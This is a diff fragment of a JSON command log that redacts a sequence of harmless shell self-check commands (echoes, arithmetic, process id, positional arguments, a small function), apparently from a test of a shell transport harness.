+        "command": "[command withheld]",
         "since_prev_ms": 0,
         "at": "2026-11-27T14:49:12.161000Z"
       },
       {
         "seq": 14,
-        "command": "echo 'check_dea61c49877f540c096e2a7d0a26a78d_small_control|check_dea61c49877f540c096e2a7d0a26a78d'",
+        "command": "echo [arguments withheld]",
         "since_prev_ms": 573,
         "at": "2026-11-27T14:49:12.735000Z"
       },
       {
         "seq": 15,
-        "command": "echo 'check_dea61c49877f540c096e2a7d0a26a78d_small_math|'\"$((170*305+60))\"",
+        "command": "echo [arguments withheld]",
         "since_prev_ms": 0,
         "at": "2026-11-27T14:49:12.735000Z"
       },
       {
         "seq": 16,
-        "command": "echo 'check_dea61c49877f540c096e2a7d0a26a78d_small_pid|'\"$$\"",
+        "command": "echo [arguments withheld]",
         "since_prev_ms": 0,
         "at": "2026-11-27T14:49:12.736000Z"
       },
       {
         "seq": 17,
-        "command": "set -- 'check_dea61c49877f540c096e2a7d0a26a78d_arg1' 'check_dea61c49877f540c096e2a7d0a26a78d_arg2'; echo 'check_dea61c49877f540c096e2a7d0a26a78d_small_positional|'\"$#|$1|$2\"",
+        "command": "[command withheld]",
         "since_prev_ms": 0,
         "at": "2026-11-27T14:49:12.736000Z"
       },
       {
         "seq": 18,
-        "command": "f_check_dea61c49877f540c096e2a7d0a26a78d() { echo 'check_dea61c49877f540c096e2a7d0a26a78d_small_function|'\"$1|$#\"; }; f_check_dea61c49877f540c096e2a7d0a26a78d 'check_dea61c49877f540c096e2a7d0a26a78d_f",
+        "command": "[command withheld]",
         "since_prev_ms": 0,
         "at": "2026-11-27T14:49:12.736000Z"
       },
       {
         "seq": 19,
-        "command": "echo 'check_dea61c49877f540c096e2a7d0a26a78d_small_done'",
+        "command": "echo [arguments withheld]",
         "since_prev_ms": 0,
         "at": "2026-11-27T14:49:12.737000Z"
       },
       {
         "seq": 20,
-        "command": "echo 'check_ef9ad7ca636fe7f70a4c3686ad86caab_small_control|check_ef9ad7ca636fe7f70a4c3686ad86caab'",
+        "command": "echo [arguments withheld]",
         "since_prev_ms": 0,
         "at": "2026-11-27T14:49:12.737000Z"
       },
       {
         "seq": 21,
-        "command": "echo 'check_ef9ad7ca636fe7f70a4c3686ad86caab_small_math|'\"$((522*738+35))\"",
+        "command": "echo [arguments withheld]",
         "since_prev_ms": 0,
         "at": "2026-11-27T14:49:12.737000Z"
       },
       {
         "seq": 22,
-        "command": "echo 'check_ef9ad7ca636fe7f70a4c3686ad86caab_small_pid|'\"$$\"",
+        "command": "echo [arguments withheld]",
         "since_prev_ms": 0,
         "at": "2026-11-27T14:49:12.738000Z"
       },
       {
         "seq": 23,
-        "command": "set -- 'check_ef9ad7ca636fe7f70a4c3686ad86caab_arg1' 'check_ef9ad7ca636fe7f70a4c3686ad86caab_arg2'; echo 'check_ef9ad7ca636fe7f70a4c3686ad86caab_small_positional|'\"$#|$1|$2\"",
+        "command": "[command withheld]",
         "since_prev_ms": 0,
         "at": "2026-11-27T14:49:12.738000Z"
       },
       {
         "seq": 24,
-        "command": "f_check_ef9ad7ca636fe7f70a4c3686ad86caab() { echo 'check_ef9ad7ca636fe7f70a4c3686ad86caab_small_function|'\"$1|$#\"; }; f_check_ef9ad7ca636fe7f70a4c3686ad86caab 'check_ef9ad7ca636fe7f70a4c3686ad86caab_f",
+        "command": "[command withheld]",
         "since_prev_ms": 0,
         "at": "2026-11-27T14:49:12.738000Z"
       },
       {
         "seq": 25,
-        "command": "echo 'check_ef9ad7ca636fe7f70a4c3686ad86caab_small_done'",
+        "command": "echo [arguments withheld]",
         "since_prev_ms": 0,
         "at": "2026-11-27T14:49:12.739000Z"
       },
       {
         "seq": 26,
-        "command": "echo; echo 'check_37f4f4c4210442d8b3ed49b18915cf24_transport_done'",
+        "command": "[command withheld]",
         "since_prev_ms": 0,
         "at": "2026-11-27T14:49:12.739000Z"
       }
